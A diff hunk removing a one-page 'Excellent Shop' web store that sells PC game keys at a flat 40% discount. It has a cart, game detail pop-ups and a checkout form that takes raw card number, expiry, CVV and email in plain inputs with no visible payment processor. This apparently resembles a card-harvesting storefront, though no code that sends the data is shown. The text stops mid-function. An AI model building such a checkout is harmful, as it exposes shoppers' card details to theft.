@@ -1,3 +1,337 @@
-<!DOCTYPE html>
-<html lang="en">
-<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=yes"><title>Excellent Shop</title><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Inter',sans-serif}body{min-height:100vh;background:linear-gradient(145deg,#1a1e2c,#0f111e);overflow-x:hidden;color:#eee}#starCanvas{position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:10}.app-container{position:relative;z-index:20;width:100%;max-width:1400px;margin:0 auto;padding:20px}.store-container{animation:fadeIn .4s}@keyframes fadeIn{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}.header{display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:15px;background:#2a2e42cc;backdrop-filter:blur(12px);border-radius:60px;padding:12px 24px;margin-bottom:30px;border:1px solid #4a4f6e}.logo h1{font-size:1.9rem;background:linear-gradient(135deg,#6c8cff,#3a5fcc);-webkit-background-clip:text;background-clip:text;color:transparent}.user-info{background:#1f2336;padding:8px 20px;border-radius:60px;display:flex;gap:12px;align-items:center}.cart-icon-btn{background:#2f354b;border:none;border-radius:60px;padding:10px 20px;font-weight:700;font-size:1rem;color:#cfd7ff;cursor:pointer;display:flex;align-items:center;gap:8px}.cart-icon-btn:hover{background:#3e4562;transform:scale(1.02)}.products-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:25px;margin:30px 0}.product-card{background:#2a2e42dd;backdrop-filter:blur(4px);border:1px solid #4a4f6e;border-radius:32px;padding:24px 20px;text-align:center;transition:.2s;cursor:pointer}.product-card:hover{transform:translateY(-6px);background:#353b55;border-color:#6c8cff}.game-img{width:100%;max-width:200px;height:auto;border-radius:20px;margin-bottom:15px;box-shadow:0 4px 12px #0000004d;aspect-ratio:16/9;object-fit:cover}.price-container{margin:14px 0}.old-price{font-size:1.1rem;color:#aaa;text-decoration:line-through;margin-right:10px}.new-price{font-size:1.8rem;font-weight:700;color:#6c8cff}.discount-badge{background:#ff4d4d;display:inline-block;padding:2px 8px;border-radius:20px;font-size:.7rem;margin-left:8px;vertical-align:middle}.btn-buy,.btn-details{background:linear-gradient(135deg,#6c8cff,#3a5fcc);border:none;width:100%;padding:10px;border-radius:40px;font-weight:700;color:#fff;cursor:pointer;margin-top:8px}.btn-details{background:linear-gradient(135deg,#4a4f6e,#2a2e42);margin-top:0}.game-modal,.cart-modal{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:#000000d9;backdrop-filter:blur(6px);justify-content:center;align-items:center;z-index:2000}.game-modal-content{background:#1e1f2e;border-radius:48px;padding:30px;width:90%;max-width:800px;max-height:85vh;overflow-y:auto;border:1px solid #6c8cff;color:#eee;position:relative}.close-game-modal,.close-cart{position:absolute;top:20px;right:30px;font-size:36px;cursor:pointer;color:#aabbff}.cart-modal-content{background:#1e1f2e;border-radius:48px;padding:28px;width:450px;max-width:90%;border:1px solid #6c8cff;position:relative;max-height:90vh;overflow-y:auto;color:#eee}.cart-modal-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:20px}.cart-items-list{max-height:300px;overflow-y:auto;margin-bottom:20px}.cart-item{display:flex;justify-content:space-between;padding:10px 0;border-bottom:1px solid #3a3e5a}.cart-total{font-weight:700;text-align:right;margin:15px 0;font-size:1.2rem}.payment-section{margin-top:20px;border-top:2px solid #3a3e5a;padding-top:20px}.card-fields input{width:100%;padding:12px;border-radius:60px;border:none;background:#2a2e42;margin-bottom:12px;color:#fff;border:1px solid #4a4f6e}.card-row{display:flex;gap:12px}.card-row input{flex:1}.pay-btn{background:#2a9d8f;border:none;width:100%;padding:14px;border-radius:60px;font-weight:700;color:#fff;font-size:1rem;cursor:pointer;margin-top:10px}footer{margin-top:50px;text-align:center;color:#7a7f9e}.error-toast{position:fixed;top:20px;right:20px;background:#ff4d4d;color:#fff;padding:12px 20px;border-radius:40px;font-weight:700;z-index:2000;box-shadow:0 4px 12px #00000080;animation:fadeOut .5s ease 3s forwards}.success-toast{background:#2a9d8f}@keyframes fadeOut{to{opacity:0;visibility:hidden}}.remove-item{background:#ff7b7b;border:none;border-radius:30px;padding:2px 10px;margin-left:8px;cursor:pointer}.game-modal-header{display:flex;gap:20px;flex-wrap:wrap;margin-bottom:20px}.game-modal-img{width:200px;border-radius:24px;object-fit:cover}.game-modal-title{font-size:2rem;margin-bottom:10px;color:#6c8cff}.game-modal-price{font-size:1.4rem;margin:10px 0}.game-modal-desc{margin:15px 0;line-height:1.5}.specs{background:#2a2e42;padding:15px;border-radius:24px;margin:15px 0}.specs h4{margin-bottom:10px;color:#a5bdff}.buy-modal-btn{background:#2a9d8f;border:none;padding:12px 30px;border-radius:60px;font-weight:700;font-size:1.2rem;cursor:pointer;margin-top:10px}</style></head><body><canvas id="starCanvas"></canvas><div class="app-container"><div id="storeSection" class="store-container"><div class="header"><div class="logo"><h1>✨ Excellent Shop</h1></div><div class="user-info"><span>👤 guest</span></div><button class="cart-icon-btn" id="openCartBtn">🛒 cart (<span id="cartCount">0</span>)</button></div><div class="products-grid" id="gamesGrid"></div><footer>⭐ click "details" for description and requirements ⭐</footer></div></div><div id="cartModal" class="cart-modal"><div class="cart-modal-content"><div class="cart-modal-header"><h3>🛒 your cart</h3><span class="close-cart" id="closeCartBtn">&times;</span></div><div class="cart-items-list" id="cartItemsList">empty</div><div class="cart-total" id="modalCartTotal">Total: 0 $</div><div class="payment-section"><div class="card-fields"><input type="text" id="cardNumber" placeholder="Card Number" autocomplete="off"><div class="card-row"><input type="text" id="cardExpiry" placeholder="MM/YY" autocomplete="off"><input type="text" id="cardCvv" placeholder="CVV" autocomplete="off"></div><input type="text" id="steamEmail" placeholder="Email for key (required)"></div><button class="pay-btn" id="finalPayBtn">💫 Pay order</button></div></div></div><div id="gameModal" class="game-modal"><div class="game-modal-content"><span class="close-game-modal">&times;</span><div id="gameModalBody"></div></div></div><script>const games=[{name:"Elden Ring",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/11906264/2a0000018cab045be221e803de108b368dca/orig",genre:"Action RPG",dev:"FromSoftware",year:2022,desc:"Epic fantasy from the creators of Dark Souls. Explore the Lands Between, fight demonic bosses, and uncover the secrets of the Elden Ring.",requirements:"OS: Windows 10, CPU: Intel Core i5-8400, RAM: 16 GB, GPU: GTX 1060 6GB, Storage: 60 GB"},{name:"Cyberpunk 2077",oldPrice:24.99,img:"https://gameguru.ru/media/wallpaper/26491/Cyberpunk2077NG_Cover_art_RGB-en.jpg",genre:"Open-world RPG",dev:"CD Projekt Red",year:2020,desc:"Role-playing game set in a dystopian Night City. Become mercenary V and decide the city's fate.",requirements:"OS: Windows 10, CPU: Intel i5-3570K, RAM: 8 GB, GPU: GTX 970, Storage: 70 GB"},{name:"Baldur's Gate 3",oldPrice:35.99,img:"https://avatars.mds.yandex.net/get-mpic/16273139/2a00000198b96f88b578079fd893dd245648/orig",genre:"CRPG",dev:"Larian Studios",year:2023,desc:"Legendary D&D-based RPG. Gather your party, explore Faerûn, and fight dark forces.",requirements:"OS: Windows 10, CPU: Intel i5-4690, RAM: 8 GB, GPU: GTX 1060 6GB, Storage: 150 GB"},{name:"Hogwarts Legacy",oldPrice:27.99,img:"https://i.playground.ru/e/8654UqFU1HNVh2myfvv5fw.jpeg",genre:"Action RPG",dev:"Avalanche Software",year:2023,desc:"Discover Hogwarts in the 1800s. Learn spells, tend magical beasts, and uncover an ancient secret.",requirements:"OS: Windows 10, CPU: Intel i5-6600, RAM: 16 GB, GPU: GTX 960 4GB, Storage: 85 GB"},{name:"Red Dead Redemption 2",oldPrice:29.99,img:"https://i.ytimg.com/vi/1CBUhXhW9no/maxresdefault.jpg",genre:"Action-Adventure",dev:"Rockstar Games",year:2018,desc:"Western epic about the Van der Linde gang. Huge open world, gripping story, realistic gameplay.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 770, Storage: 150 GB"},{name:"The Witcher 3",oldPrice:12.99,img:"https://img.ixbt.site/live/images/original/07/17/73/2021/07/27/f086d04b10.png",genre:"Action RPG",dev:"CD Projekt Red",year:2015,desc:"Final chapter of Geralt of Rivia's adventures. Monster hunting, political intrigue, epic story.",requirements:"OS: Windows 7, CPU: Intel i5-2500K, RAM: 6 GB, GPU: GTX 660, Storage: 50 GB"},{name:"Call of Duty: MW III",oldPrice:39.99,img:"https://gameluster.com/wp-content/uploads/2023/08/Screenshot-2023-08-07-at-22.28.36.jpg",genre:"FPS",dev:"Sledgehammer Games",year:2023,desc:"New installment of Modern Warfare. Intense campaign and multiplayer with legendary characters.",requirements:"OS: Windows 10, CPU: Intel i5-6600, RAM: 12 GB, GPU: GTX 1060, Storage: 80 GB"},{name:"Starfield",oldPrice:34.99,img:"https://i.playground.ru/e/sNic15fifv02jPXKlr8fxQ.jpeg",genre:"Sci-Fi RPG",dev:"Bethesda",year:2023,desc:"Space epic from the creators of Skyrim. Explore thousands of planets, build ships, uncover universal secrets.",requirements:"OS: Windows 10, CPU: Intel i5-8400, RAM: 16 GB, GPU: GTX 1070 Ti, Storage: 125 GB"},{name:"Diablo IV",oldPrice:31.99,img:"https://avatars.mds.yandex.net/get-mpic/11047949/2a0000018ef6d92bac2fe6a0b6db1f982e26/9hq",genre:"Action RPG",dev:"Blizzard",year:2023,desc:"Dark fantasy fighting hell's forces. Classes, loot, co-op, open world of Sanctuary.",requirements:"OS: Windows 10, CPU: Intel i5-4670K, RAM: 8 GB, GPU: GTX 970, Storage: 90 GB"},{name:"FIFA 24",oldPrice:24.99,img:"https://www.notebookcheck.net/fileadmin/Notebooks/Sonstiges/Games/FC24/4zu3_fc24.jpg",genre:"Sports",dev:"EA Sports",year:2023,desc:"Football simulator with licensed leagues and improved physics. Career and online modes.",requirements:"OS: Windows 10, CPU: Intel i5-6600K, RAM: 8 GB, GPU: GTX 1050 Ti, Storage: 100 GB"},{name:"Resident Evil 4",oldPrice:27.99,img:"https://vkplay.ru/hotbox/content_files/news/2023/01/23/d9bdb9491aa449e18ecb0771154646fc.jpg",genre:"Survival Horror",dev:"Capcom",year:2023,desc:"Remake of the cult classic. Leon Kennedy rescues the president's daughter from a possessed Spanish village.",requirements:"OS: Windows 10, CPU: Intel i5-7500, RAM: 8 GB, GPU: GTX 1050 Ti, Storage: 60 GB"},{name:"Atomic Heart",oldPrice:22.99,img:"https://trashbox.ru/ifiles2/1748048_37a37c_logo4.jpg/2023-01-03-novye-lokacii-vragi-i-istorii-no-nikakogo-multipleera-1.webp",genre:"Action FPS",dev:"Mundfish",year:2023,desc:"Soviet retrofuturism. Fight rogue robots inside a classified facility.",requirements:"OS: Windows 10, CPU: Intel i5-4460, RAM: 8 GB, GPU: GTX 1060, Storage: 90 GB"},{name:"Hollow Knight",oldPrice:9.99,img:"https://ixbt.online/live/images/original/16/66/51/2020/07/25/df1e56952d.jpg",genre:"Metroidvania",dev:"Team Cherry",year:2017,desc:"Atmospheric platformer about a beetle knight in a forgotten insect kingdom.",requirements:"OS: Windows 7, CPU: Intel Core 2 Duo, RAM: 2 GB, GPU: 512 MB, Storage: 9 GB"},{name:"Stray",oldPrice:11.99,img:"https://avatars.mds.yandex.net/get-mpic/4948493/2a0000019327cadf8f3ba5038f8599d8df6a/orig",genre:"Adventure",dev:"BlueTwelve",year:2022,desc:"Play as a stray cat in a cyberpunk world. Solve puzzles and find your way to the surface.",requirements:"OS: Windows 10, CPU: Intel i5-2300, RAM: 8 GB, GPU: GTX 650 Ti, Storage: 10 GB"},{name:"God of War",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/4429951/2a000001910845bbc0f63601df2051e5f541/orig",genre:"Action-Adventure",dev:"Santa Monica",year:2018,desc:"Kratos raises his son in the harsh world of Norse mythology. Epic battles and touching story.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 960, Storage: 70 GB"},{name:"Marvel's Spider-Man Remastered",oldPrice:34.99,img:"https://pic.rutubelist.ru/video/2025-08-05/81/27/8127886945e75bad100f910bf3d0ea94.jpg",genre:"Action",dev:"Insomniac",year:2020,desc:"Peter Parker fights crime in New York. Amazing web-swinging and dynamic combat.",requirements:"OS: Windows 10, CPU: Intel i5-4460, RAM: 16 GB, GPU: GTX 960, Storage: 75 GB"},{name:"Horizon Zero Dawn",oldPrice:27.99,img:"https://avatars.mds.yandex.net/get-mpic/12256862/2a00000197ea535bc6e53948118bbcb5333b/orig",genre:"Action RPG",dev:"Guerrilla",year:2017,desc:"Aloy hunts mechanical dinosaurs in a post-apocalyptic world. Open world and stealth.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 780, Storage: 100 GB"},{name:"Days Gone",oldPrice:24.99,img:"https://avatars.mds.yandex.net/get-mpic/3927667/2a00000197ea62fecac80a8e7d6fc7511a72/orig",genre:"Survival",dev:"Bend Studio",year:2019,desc:"Biker Deacon St. John survives in a world filled with freakers. Dynamic weather and hordes.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 780, Storage: 70 GB"},{name:"Death Stranding",oldPrice:24.99,img:"https://avatars.mds.yandex.net/get-mpic/12585941/2a00000195b023e2aa3ddc3c82674bddf8d5/orig",genre:"Action",dev:"Kojima Productions",year:2019,desc:"Sam Bridges delivers cargo in isolated America. Connect cities, fight BTs.",requirements:"OS: Windows 10, CPU: Intel i5-3470, RAM: 8 GB, GPU: GTX 1050 Ti, Storage: 80 GB"},{name:"Final Fantasy VII Remake Intergrade",oldPrice:39.99,img:"https://cdn2.unrealengine.com/final-fantasy-vii-remake-intergrade-comes-to-epic-games-store-december-16-2560x1440-2bc617f7d573.jpg",genre:"JRPG",dev:"Square Enix",year:2021,desc:"Remake of the legendary game. Cloud and allies fight the Shinra corporation. Dynamic battles.",requirements:"OS: Windows 10, CPU: Intel i5-3330, RAM: 8 GB, GPU: GTX 780, Storage: 100 GB"},{name:"Sekiro: Shadows Die Twice",oldPrice:29.99,img:"https://i.playground.ru/e/FncrnSCqxV6s3oNQF8jhyg.jpeg",genre:"Action-Adventure",dev:"FromSoftware",year:2019,desc:"Samurai action with high difficulty. Prosthetic arm, parkour, spectacular bosses.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 970, Storage: 25 GB"},{name:"Assassin's Creed Valhalla",oldPrice:27.99,img:"https://ir.ozone.ru/s3/multimedia-1-p/7310374225.jpg",genre:"Action RPG",dev:"Ubisoft",year:2020,desc:"Viking Eivor conquers England. Raids, settlements, sea battles, mythological arcs.",requirements:"OS: Windows 10, CPU: Intel i5-4460, RAM: 8 GB, GPU: GTX 960, Storage: 160 GB"},{name:"Far Cry 6",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/4343038/2a0000019083bdd9c202acfff173d7e2815a/orig",genre:"FPS",dev:"Ubisoft",year:2021,desc:"Guerrilla warfare on the fictional island of Yara. Huge arsenal, vehicles, animal companions.",requirements:"OS: Windows 10, CPU: Intel i5-4460, RAM: 8 GB, GPU: GTX 960, Storage: 60 GB"},{name:"Watch Dogs: Legion",oldPrice:24.99,img:"https://i.ytimg.com/vi/X8ucUN6rQSY/maxresdefault.jpg",genre:"Action-Adventure",dev:"Ubisoft",year:2020,desc:"Hack and recruit any NPC in London. Resistance against an authoritarian regime.",requirements:"OS: Windows 10, CPU: Intel i5-4460, RAM: 8 GB, GPU: GTX 960, Storage: 45 GB"},{name:"Doom Eternal",oldPrice:19.99,img:"https://i.ytimg.com/vi/TIhzJ6U4ZXw/maxresdefault.jpg",genre:"FPS",dev:"id Software",year:2020,desc:"Relentless action. Destroy demons at breakneck speed using a massive arsenal.",requirements:"OS: Windows 10, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 1060, Storage: 50 GB"},{name:"Control",oldPrice:19.99,img:"https://cdn2.unrealengine.com/Diesel%2Fblog%2Fcontrol-pre-purchase%2FControl_GDC_News_2560x1440-2560x1440-d6bed801c1797a2a9062faaf82c7eafcc6d7c7a2.jpg",genre:"Action",dev:"Remedy",year:2019,desc:"Jesse Faden explores the Federal Bureau of Control using supernatural abilities. Surreal world.",requirements:"OS: Windows 10, CPU: Intel i5-7500, RAM: 8 GB, GPU: GTX 1060, Storage: 42 GB"},{name:"Metro Exodus",oldPrice:19.99,img:"https://i.playground.ru/p/tjzzerKeNVbGR_uEhWIEeg.jpeg",genre:"Survival FPS",dev:"4A Games",year:2019,desc:"Artyom leaves the Moscow metro and travels across post-apocalyptic Russia by train. Seasons change.",requirements:"OS: Windows 10, CPU: Intel i5-4440, RAM: 8 GB, GPU: GTX 670, Storage: 59 GB"},{name:"Borderlands 3",oldPrice:24.99,img:"https://i.playground.ru/e/aky7x1oiJbQcaHngNqFXNQ.jpeg",genre:"Looter Shooter",dev:"Gearbox",year:2019,desc:"Billions of guns, crazy humor, co-op. Defeat the Calypso twins and find the vault.",requirements:"OS: Windows 10, CPU: Intel i5-3570, RAM: 6 GB, GPU: GTX 680, Storage: 75 GB"},{name:"Mortal Kombat 11",oldPrice:19.99,img:"https://images.stopgame.ru/news/2019/01/14/MaqO9N1.jpg",genre:"Fighting",dev:"NetherRealm",year:2019,desc:"Brutal fighting game with fatalities. Guest characters, story campaign, customization.",requirements:"OS: Windows 10, CPU: Intel i5-750, RAM: 8 GB, GPU: GTX 670, Storage: 60 GB"},{name:"Street Fighter 6",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/18211310/2a0000019ae90800db4bc45521faf50062ab/orig",genre:"Fighting",dev:"Capcom",year:2023,desc:"New part of the legendary series. World Tour mode, improved graphics and mechanics.",requirements:"OS: Windows 10, CPU: Intel i5-7500, RAM: 8 GB, GPU: GTX 1060, Storage: 60 GB"},{name:"Hades",oldPrice:14.99,img:"https://avatars.mds.yandex.net/get-mpic/5098271/2a00000195f29eee72ef0885c60f757e1076/orig",genre:"Roguelike",dev:"Supergiant",year:2020,desc:"God of death Zagreus tries to escape the underworld. Dynamic action, unique story and characters.",requirements:"OS: Windows 7, CPU: Intel i5-760, RAM: 8 GB, GPU: GTX 650, Storage: 15 GB"},{name:"Dead Cells",oldPrice:12.99,img:"https://i.playground.ru/e/HzTou3EsEvVS1GVSolMwNw.jpeg",genre:"Roguelite",dev:"Motion Twin",year:2018,desc:"Fast-paced action-platformer with procedurally generated levels. Millions of weapon combos.",requirements:"OS: Windows 7, CPU: Intel i5-2500K, RAM: 4 GB, GPU: 1 GB, Storage: 6 GB"},{name:"RimWorld",oldPrice:13.99,img:"https://avatars.mds.yandex.net/get-entity_search/2376568/1249167832/S600xU_2x",genre:"Simulation",dev:"Ludeon Studios",year:2018,desc:"Colony survival on an alien planet. Manage settlers, build a base, survive random events.",requirements:"OS: Windows 7, CPU: Intel i5, RAM: 4 GB, GPU: 1 GB, Storage: 1 GB"},{name:"Factorio",oldPrice:11.99,img:"https://images.steamusercontent.com/ugc/930435938224615868/0A34DC52716EDD9929B3A4D2790D9949DBA87408/?imw=512&amp;imh=288&amp;ima=fit&amp;impolicy=Letterbox&amp;imcolor=%23000000&amp;letterbox=true",genre:"Automation",dev:"Wube Software",year:2020,desc:"Build factories, automate mining and production, defend against aliens.",requirements:"OS: Windows 10, CPU: Intel i5, RAM: 8 GB, GPU: 2 GB, Storage: 3 GB"},{name:"Disco Elysium - The Final Cut",oldPrice:14.99,img:"https://avatars.mds.yandex.net/get-mpic/12535611/2a0000018fbd1b53ad9df3468f5a34ab7d3f/orig",genre:"RPG",dev:"ZA/UM",year:2019,desc:"Detective RPG with no combat. Explore the mind of a drunk detective, solve a murder.",requirements:"OS: Windows 7, CPU: Intel i5-750, RAM: 4 GB, GPU: Intel HD Graphics, Storage: 22 GB"},{name:"Outer Wilds",oldPrice:12.99,img:"https://i.playground.ru/e/VZJTgU4vji4qmEq0RsUrJg.jpeg",genre:"Adventure",dev:"Mobius Digital",year:2019,desc:"Space detective sandbox. Explore a time loop and the secrets of a solar system.",requirements:"OS: Windows 7, CPU: Intel i5-2300, RAM: 8 GB, GPU: GTX 660, Storage: 8 GB"},{name:"Subnautica",oldPrice:11.99,img:"https://cdn1.epicgames.com/offer/jaguar/SN_EpicLandscape_2560x1440-68271847bd0a1a7adac3992f9d2a996a_2560x1440-984d9943bcc436738c44220778d4407d",genre:"Survival",dev:"Unknown Worlds",year:2018,desc:"Underwater survival on an alien planet. Build bases, explore the ocean, avoid sea monsters.",requirements:"OS: Windows 7, CPU: Intel i5-2400, RAM: 8 GB, GPU: GTX 550 Ti, Storage: 20 GB"},{name:"Deep Rock Galactic",oldPrice:13.99,img:"https://avatars.mds.yandex.net/get-mpic/1863454/2a00000194d2e0251b46e437ab2461911d18/orig",genre:"Co-op FPS",dev:"Ghost Ship",year:2020,desc:"Co-op shooter about space dwarf miners. Mine ore, fight alien spiders.",requirements:"OS: Windows 10, CPU: Intel i5-4590, RAM: 8 GB, GPU: GTX 960, Storage: 15 GB"},{name:"Phasmophobia",oldPrice:7.99,img:"https://avatars.mds.yandex.net/get-mpic/5303294/2a00000195a03f0f07bf87fa0c841ca7ff9c/orig",genre:"Horror",dev:"Kinetic Games",year:2020,desc:"Co-op horror about ghost hunting. Use equipment, communicate with spirits, survive.",requirements:"OS: Windows 10, CPU: Intel i5-4590, RAM: 8 GB, GPU: GTX 970, Storage: 13 GB"},{name:"Valheim",oldPrice:8.99,img:"https://i.playground.ru/e/BVIr8gdBNFfIucmm_0edGA.jpeg",genre:"Survival",dev:"Iron Gate",year:2021,desc:"Viking sandbox with procedural generation. Build ships, fight mythical monsters.",requirements:"OS: Windows 7, CPU: Intel i5-2500K, RAM: 8 GB, GPU: GTX 950, Storage: 1 GB"},{name:"V Rising",oldPrice:12.99,img:"https://i.ytimg.com/vi/r9Ot1SxgEEo/maxresdefault.jpg",genre:"Survival",dev:"Stunlock",year:2022,desc:"Survival as a vampire in an open world. Build a castle, hunt humans, fight other vampires.",requirements:"OS: Windows 10, CPU: Intel i5-6600, RAM: 12 GB, GPU: GTX 970, Storage: 7 GB"},{name:"Sons of the Forest",oldPrice:14.99,img:"https://upload.wikimedia.org/wikipedia/ru/thumb/4/43/Sons_of_the_Forest_cover.jpeg/960px-Sons_of_the_Forest_cover.jpeg",genre:"Survival Horror",dev:"Endnight",year:2023,desc:"Sequel to The Forest. Build, craft, fight cannibals and mutants on a remote island.",requirements:"OS: Windows 10, CPU: Intel i5-8400, RAM: 16 GB, GPU: GTX 1060, Storage: 20 GB"},{name:"Returnal",oldPrice:29.99,img:"https://i.playground.ru/e/ft78j5DA-W6-HZ3eer5HtQ.jpeg",genre:"Roguelike",dev:"Housemarque",year:2023,desc:"Third-person shooter with a time loop. Selene is trapped on an alien planet, dying and reborn.",requirements:"OS: Windows 10, CPU: Intel i5-6400, RAM: 16 GB, GPU: GTX 1060, Storage: 60 GB"},{name:"Ratchet & Clank: Rift Apart",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/13733939/2a00000194026a6a2fa798fafe5679877959/orig",genre:"Action",dev:"Insomniac",year:2023,desc:"Platformer with portals. Travel between dimensions, use a variety of weapons.",requirements:"OS: Windows 10, CPU: Intel i5-8400, RAM: 16 GB, GPU: GTX 1060, Storage: 40 GB"},{name:"The Last of Us Part I",oldPrice:29.99,img:"https://i.ytimg.com/vi/FaoyVhszUWk/maxresdefault.jpg?v=69b61737",genre:"Action-Adventure",dev:"Naughty Dog",year:2022,desc:"Remake of the legendary story. Joel and Ellie survive in post-apocalyptic America.",requirements:"OS: Windows 10, CPU: Intel i5-6600, RAM: 16 GB, GPU: GTX 970, Storage: 100 GB"},{name:"Uncharted: Legacy of Thieves Collection",oldPrice:19.99,img:"https://avatars.mds.yandex.net/get-mpic/6065438/2a00000191545efc5358f9ee6e43e64fb6ae/orig",genre:"Action-Adventure",dev:"Naughty Dog",year:2022,desc:"Two adventures of Nathan Drake and Chloe Frazer. Treasure hunting, puzzles, shootouts.",requirements:"OS: Windows 10, CPU: Intel i5-4430, RAM: 8 GB, GPU: GTX 960, Storage: 120 GB"},{name:"Sackboy: A Big Adventure",oldPrice:24.99,img:"https://i.playground.ru/e/wkRx2ibGxilXDqUZtdSJig.jpeg",genre:"Platformer",dev:"Sumo Digital",year:2022,desc:"3D platformer with co-op. Cute main character from LittleBigPlanet.",requirements:"OS: Windows 10, CPU: Intel i5-6400, RAM: 8 GB, GPU: GTX 960, Storage: 60 GB"},{name:"Forspoken",oldPrice:25.99,img:"https://avatars.mds.yandex.net/get-mpic/16488918/2a00000197ab893a8d122d0dbac299e27e00/orig",genre:"Action RPG",dev:"Luminous",year:2023,desc:"A girl from New York is transported to a fantasy world and gains magical abilities.",requirements:"OS: Windows 10, CPU: Intel i7-3770, RAM: 16 GB, GPU: GTX 1060, Storage: 150 GB"},{name:"Wo Long: Fallen Dynasty",oldPrice:25.99,img:"https://shared.akamai.steamstatic.com/store_item_assets/steam/apps/1448440/dcb5987b4ea792958bc86ecc2887ac12318b904b/capsule_616x353.jpg?t=1760595126",genre:"Action",dev:"Team Ninja",year:2023,desc:"Three Kingdoms-inspired action game. Parry and magic.",requirements:"OS: Windows 10, CPU: Intel i5-8400, RAM: 16 GB, GPU: GTX 1650, Storage: 60 GB"},{name:"Wild Hearts",oldPrice:29.99,img:"https://avatars.mds.yandex.net/get-mpic/5288781/2a00000193dec0b64107e28bf4e8790f6c8d/orig",genre:"Action",dev:"Omega Force",year:2023,desc:"Hunt giant monsters using ancient technology. Co-op for up to 3 players.",requirements:"OS: Windows 10, CPU: Intel i5-8400, RAM: 16 GB, GPU: GTX 1060, Storage: 80 GB"}];let cart=[];function getDiscountedPrice(p){return+(p*0.6).toFixed(2)}function addItemToCart(i){cart.push(i);updateCartUI()}function updateCartUI(){document.getElementById('cartCount').innerText=cart.length;renderCartModal()}function renderCartModal(){let c=document.getElementById('cartItemsList'),t=document.getElementById('modalCartTotal');if(!c)return;if(cart.length===0){c.innerHTML='<p>✨ cart is empty ✨</p>';t.innerText='Total: 0 $';return}let total=0,html='';cart.forEach((item,idx)=>{let p=item.price||0;total+=p;html+=`<div class="cart-item"><span>${item.name}</span><span>${p.toFixed(2)} $ <button class="remove-item" data-idx="${idx}" style="background:#ff7b7b; border:none; border-radius:30px; padding:2px 10px; margin-left:8px;">x</button></span></div>`});c.innerHTML=html;t.innerText=`Total: ${total.toFixed(2)} $`;document.querySelectorAll('.remove-item').forEach(btn=>{btn.addEventListener('click',()=>{cart.splice(parseInt(btn.getAttribute('data-idx')),1);updateCartUI()})})}function renderGames(){let grid=document.getElementById('gamesGrid');grid.innerHTML='';games.forEach((g,idx)=>{let newP=getDiscountedPrice(g.oldPrice);let card=document.createElement('div');card.className='product-card';card.innerHTML=`<img src="${g.img}" class="game-img" alt="${g.name}" loading="lazy" onerror="this.src='https://via.placeholder.com/200x200?text=No+Image'"><h3>${g.name}</h3><div class="price-container"><span class="old-price">${g.oldPrice.toFixed(2)} $</span><span class="new-price">${newP} $</span><span class="discount-badge">-40%</span></div><button class="btn-details" data-index="${idx}">📖 details</button><button class="btn-buy" data-name="${g.name}" data-price="${newP}">🛒 buy</button>`;grid.appendChild(card)});document.querySelectorAll('.btn-details').forEach(btn=>{btn.addEventListener('click',function(e){e.stopPropagation();let game=games[parseInt(this.getAttribute('data-index'))];let newP=getDiscountedPrice(game.oldPrice);document.getElementById('gameModalBody').innerHTML=`<div class="game-modal-header"><img src="${game.img}" class="game-modal-img" onerror="this.src='https://via.placeholder.com/200x200'"><div><div class="game-modal-title">${game.name}</div><div class="game-modal-price"><span class="old-price" style="font-size:1rem;">${game.oldPrice.toFixed(2)} $</span> → <strong style="color:#6c8cff;font-size:1.8rem;">${newP} $</strong> <span class="discount-badge">-40%</span></div><div><strong>Genre:</strong> ${game.genre}</div><div><strong>Developer:</strong> ${game.dev}</div><div><strong>Release year:</strong> ${game.year}</div></div></div><div class="game-modal-desc">${game.desc}</div><div class="specs"><h4>🖥️ System requirements (minimum):</h4><p>${game.requirements}</p></div><button class="buy-modal-btn" data-name="${game.name}" data-price="${newP}">💎 Add to cart for ${newP} $</button>`;document.getElementById('gameModal').style.display='flex';document.querySelector('.buy-modal-btn')?.addEventListener('click',()=>{addItemToCart({name:game.name,price:newP});document.getElementById('gameModal').style.display='none';showToast('✅ Item added to cart!','success')})})});document.querySelectorAll('.btn-buy').forEach(btn=>{btn.addEventListener('click',function(e){e.stopPropagation();let name=this.getAttribute('data-name');let price=parseFloat(this.getAttribute('data-price'));addItemToCart({name:name,price:price});showToast('✅ Added to cart','success')})})}function showToast(m,t='error'){document.querySelectorAll('.error-toast,.success-toast').forEach(e=>e.remove());let toast=document.createElement('div');toast.className=t==='error'?'error-toast':'error-toast success-toast';toast.innerText=m;document.body.appendChild(toast);setTimeout(()=>toast.remove(),3000)}const canvas=document.getElementById('starCanvas'),ctx=canvas.getContext('2d');let stars=[];function resizeCanvas(){canvas.width=window.innerWidth;canvas.height=window.innerHeight}window.addEventListener('resize',resizeCanvas);resizeCanvas();function createStar(){return{x:Math.random()*canvas.width,y:Math.random()*canvas.height,size:Math.random()*4+2,speedY:Math.random()*1.5+0.7,opacity:Math.random()*0.6+0.3}}for(let i=0;i<200;i++)stars.push(createStar());function drawStar(c,x,y,s,o){c.save();c.translate(x,y);c.beginPath();let spikes=5,outer=s,inner=s*0.4,rot=Math.PI/2*3,step=Math.PI/spikes;c.moveTo(0,-outer);for(let i=0;i<spikes;i++){let x1=Math.sin(rot)*inner,y1=-Math.cos(rot)*inner;c.lineTo(x1,y1);rot+=step;let 